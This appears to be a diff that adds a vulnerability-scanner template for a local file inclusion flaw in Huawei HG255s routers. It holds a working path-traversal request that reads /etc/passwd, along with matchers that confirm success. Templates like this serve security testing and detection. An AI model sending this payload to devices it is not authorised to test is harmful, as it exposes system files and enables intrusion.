@@ -1,0 +1,23 @@
+id: huawei-hg255s-lfi
+info:
+  name: Huawei HG255s - Local File Inclusion
+  severity: high
+  tags:
+  - huawei
+  - lfi
+  - router
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/css/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: status
+    status:
+    - 200
